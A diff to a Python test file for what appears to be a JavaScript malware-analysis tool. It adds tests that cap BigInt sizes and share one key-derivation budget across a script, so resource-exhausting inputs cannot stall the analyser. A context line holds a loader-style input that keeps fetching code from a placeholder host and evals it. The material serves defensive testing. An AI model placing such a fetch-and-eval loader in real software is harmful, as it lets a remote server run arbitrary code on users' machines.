@@ -154,3 +154,65 @@ def test_ordinary_code_says_nothing(code: str) -> None:
 def test_a_loop_that_waits_for_its_server_ends() -> None:
     r = js_eval.resolve("async function* p(){while(true){yield await fetch('https://cdn-update.example.net/t')}} (async()=>{for await(const c of p()) eval(c)})()")
     assert r.stats["seconds"] < 10
+
+
+# --- limits: a script cannot take the memory or the time of the analysis ------------------------------------
+@pytest.mark.parametrize("code", [
+    "let a=3n; for(let i=0;i<64;i++) a=a*a;", "let a=2n; for(let i=0;i<64;i++) a=a**2n;", "let a=1n<<200000n; a=a*a;",
+    "let a=1n<<9007199254740991n;", "let a=1n>>-9007199254740991n;", "let a=2n**9007199254740991n;",
+])
+def test_the_result_of_a_bigint_operation_has_a_limit(code: str) -> None:
+    r = js_eval.resolve(code + "eval('never')")
+    assert r.stats["seconds"] < 5 and "never" not in [str(s.data) for s in r.stages]
+
+
+def test_bigint_operations_under_the_limit() -> None:
+    from docutracex.resolve import js_modern as jm
+    top = 1 << (jm.MAX_BITS - 1)
+    assert jm.big_op("*", 1 << 1000, 1 << 1000) == 1 << 2000 and jm.big_op("<<", 0, 1 << 60) == 0 and jm.big_op("**", 1, 1 << 60) == 1
+    for op, a, b in (("*", top, 4), ("<<", 1, jm.MAX_BITS), ("**", 2, jm.MAX_BITS), ("+", top << 2, 1)):
+        with pytest.raises(js_eval.Limit):
+            jm.big_op(op, a, b)
+    # as BigInt.prototype code of the usual ciphers: 64-bit products that wrap
+    assert "13816" in runs("eval(String(BigInt.asUintN(64, (0xffffffffffffffffn*0xffffffffffffffffn+13815n))))")
+
+
+@pytest.mark.parametrize("fn", ["asUintN", "asIntN"])
+@pytest.mark.parametrize("bits", ["9007199254740991", "1e12", "Infinity", "-1"])
+def test_the_bits_of_asuintn_and_asintn_have_a_limit(fn: str, bits: str) -> None:
+    r = js_eval.resolve(f"let a=BigInt.{fn}({bits},-5n); eval('never')")
+    assert r.stats["seconds"] < 5 and not r.stages
+
+
+@pytest.mark.parametrize("call", [
+    "c.pbkdf2Sync('pw','s'+i,300000,32,'sha256')",
+    "c.pbkdf2Sync('pw','s'+i,5000,4096,'sha1')",                 # few rounds, but a key of 205 pieces
+    "c.scryptSync('pw','s'+i,32)",
+    "(i%2?c.scryptSync('pw','s'+i,32):c.pbkdf2Sync('pw','s'+i,300000,32,'sha256'))",
+])
+def test_deriving_keys_has_one_budget_for_the_whole_script(call: str, monkeypatch: pytest.MonkeyPatch) -> None:
+    from docutracex.resolve import js_modern as jm
+    done: list[int] = []
+    real_p, real_s = hashlib.pbkdf2_hmac, hashlib.scrypt
+
+    def pbkdf2(name: str, pw: bytes, salt: bytes, rounds: int, size: int) -> bytes:
+        done.append(rounds * -(-size // hashlib.new(name).digest_size))
+        return real_p(name, pw, salt, 1, size)
+
+    def scrypt(pw: bytes, *, salt: bytes, n: int, r: int, p: int, dklen: int, maxmem: int) -> bytes:
+        done.append(2 * n * r * p)
+        return real_s(pw, salt=salt, n=2, r=1, p=1, dklen=dklen)
+
+    monkeypatch.setattr(jm.hashlib, "pbkdf2_hmac", pbkdf2)
+    monkeypatch.setattr(jm.hashlib, "scrypt", scrypt)
+    js_eval.resolve(f"const c=require('crypto'); let bad=0; for(let i=0;i<200;i++) {{ try {{ {call} }} catch(e) {{ bad++ }} }} eval('left '+bad)")
+    assert 2 <= len(done) < 200 and jm.MAX_KDF // 2 < sum(done) <= jm.MAX_KDF
+    done.clear()
+    js_eval.resolve(f"const c=require('crypto'), i=0; {call}")   # the next script starts with its own
+    assert len(done) == 1
+
+
+def test_webcrypto_spends_the_same_budget() -> None:
+    r = js_eval.resolve("""(async()=>{const k=await crypto.subtle.importKey('raw',new TextEncoder().encode('pw'),'PBKDF2',false,['deriveBits']);
+let n=0; for(let i=0;i<50;i++){try{await crypto.subtle.deriveBits({name:'PBKDF2',salt:new Uint8Array(8),iterations:900000,hash:'SHA-256'},k,256);n++}catch(e){}} eval('done '+n)})()""")
+    assert [str(s.data) for s in r.stages] == ["done 4"]
